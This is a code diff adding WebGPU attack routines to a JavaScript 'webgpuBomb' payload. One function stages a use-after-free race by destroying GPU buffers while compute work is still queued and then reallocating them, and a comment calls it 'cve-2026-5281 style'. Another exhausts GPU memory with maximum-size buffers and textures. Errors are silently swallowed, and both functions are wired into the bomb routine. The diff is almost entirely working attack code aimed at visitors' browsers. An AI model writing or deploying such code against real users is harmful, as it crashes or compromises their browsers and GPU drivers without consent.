@@ -236,10 +236,171 @@
         }
     }
 
+    const UAF_COMPUTE = `
+@group(0) @binding(0) var<storage, read_write> b : array<u32>;
+@compute @workgroup_size(64) fn main(@builtin(global_invocation_id) gid: vec3u) {
+    let n = arrayLength(&b);
+    var x: u32 = gid.x;
+    for (var i: u32 = 0u; i < 4096u; i = i + 1u) {
+        x = b[(x + i) % n] ^ (x * 1664525u + 1013904223u);
+        b[(gid.x + i) % n] = x;
+    }
+}
+`;
+
+    // cve-2026-5281 style race: destroy buffers while gpu work is still queued
+    async function gpuUafRace() {
+        let adapter;
+        try {
+            adapter = await navigator.gpu.requestAdapter({ powerPreference: 'high-performance' });
+        } catch (e) {
+            return;
+        }
+        if (!adapter) return;
+
+        let device;
+        try {
+            device = await adapter.requestDevice();
+        } catch (e) {
+            return;
+        }
+
+        CC._gpuKeep = CC._gpuKeep || [];
+        CC._gpuKeep.push(device);
+        let lost = false;
+        device.lost.then(function () { lost = true; }).catch(function () {});
+        if (device.addEventListener) device.addEventListener('uncapturederror', function () {});
+
+        let pipe = null;
+        let layout = null;
+        try {
+            const mod = device.createShaderModule({ code: UAF_COMPUTE });
+            pipe = await device.createComputePipelineAsync({
+                layout: 'auto',
+                compute: { module: mod, entryPoint: 'main' }
+            });
+            layout = pipe.getBindGroupLayout(0);
+        } catch (e) {
+            return;
+        }
+
+        const USAGE = GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_DST | GPUBufferUsage.COPY_SRC;
+
+        for (let attempt = 0; attempt < 1000 && !lost; attempt++) {
+            try {
+                const buffers = [];
+                const sizes = [];
+                for (let i = 0; i < 200; i++) {
+                    const size = 4 * (256 + CC.rand(65536));
+                    sizes.push(size);
+                    const buf = device.createBuffer({ size: size, usage: USAGE });
+                    buffers.push(buf);
+                    CC._gpuKeep.push(buf);
+                }
+
+                const bgs = [];
+                for (let i = 0; i < buffers.length; i++) {
+                    bgs.push(device.createBindGroup({
+                        layout: layout,
+                        entries: [{ binding: 0, resource: { buffer: buffers[i] } }]
+                    }));
+                }
+
+                const enc = device.createCommandEncoder();
+                for (let i = 0; i < 32; i++) {
+                    const pass = enc.beginComputePass();
+                    pass.setPipeline(pipe);
+                    pass.setBindGroup(0, bgs[i % bgs.length]);
+                    pass.dispatchWorkgroups(4096);
+                    pass.end();
+                }
+                device.queue.submit([enc.finish()]);
+
+                for (let i = 0; i < buffers.length; i++) {
+                    try { buffers[i].destroy(); } catch (e) {}
+                }
+
+                const reuse = [];
+                for (let i = 0; i < buffers.length; i++) {
+                    try {
+                        const buf = device.createBuffer({ size: sizes[i], usage: USAGE });
+                        const bg = device.createBindGroup({
+                            layout: layout,
+                            entries: [{ binding: 0, resource: { buffer: buf } }]
+                        });
+                        reuse.push({ buf: buf, bg: bg });
+                        CC._gpuKeep.push(buf);
+                    } catch (e) {}
+                }
+
+                const enc2 = device.createCommandEncoder();
+                for (let i = 0; i < 32 && reuse.length; i++) {
+                    const pass = enc2.beginComputePass();
+                    pass.setPipeline(pipe);
+                    pass.setBindGroup(0, reuse[i % reuse.length].bg);
+                    pass.dispatchWorkgroups(4096);
+                    pass.end();
+                }
+                device.queue.submit([enc2.finish()]);
+            } catch (e) {}
+            await CC.sleep(0);
+        }
+    }
+
+    async function gpuMemoryHog() {
+        let adapter;
+        try {
+            adapter = await navigator.gpu.requestAdapter();
+        } catch (e) {
+            return;
+        }
+        if (!adapter) return;
+
+        let device;
+        try {
+            device = await adapter.requestDevice();
+        } catch (e) {
+            return;
+        }
+
+        CC._gpuKeep = CC._gpuKeep || [];
+        CC._gpuKeep.push(device);
+        let lost = false;
+        device.lost.then(function () { lost = true; }).catch(function () {});
+        if (device.addEventListener) device.addEventListener('uncapturederror', function () {});
+
+        const maxSize = Math.min((device.limits && device.limits.maxBufferSize) || 268435456, 1024 * 1024 * 1024);
+
+        for (let i = 0; i < 512 && !lost; i++) {
+            try {
+                const buf = device.createBuffer({
+                    size: maxSize,
+                    usage: GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_DST
+                });
+                CC._gpuKeep.push(buf);
+            } catch (e) {}
+            if ((i & 7) === 0) await CC.sleep(0);
+        }
+
+        for (let i = 0; i < 96 && !lost; i++) {
+            try {
+                const tex = device.createTexture({
+                    size: [4096, 4096, 1],
+                    format: 'rgba8unorm',
+                    usage: GPUTextureUsage.TEXTURE_BINDING | GPUTextureUsage.COPY_DST | GPUTextureUsage.RENDER_ATTACHMENT
+                });
+                CC._gpuKeep.push(tex);
+            } catch (e) {}
+            if ((i & 3) === 0) await CC.sleep(0);
+        }
+    }
+
     CC.webgpuBomb = function () {
         if (!navigator || !navigator.gpu) return;
 
         CC.try(nagaPanic);
+        CC.try(function () { gpuUafRace().catch(function () {}); });
+        CC.try(function () { gpuMemoryHog().catch(function () {}); });
 
         (async function () {
             for (let d = 0; d < 8; d++) {
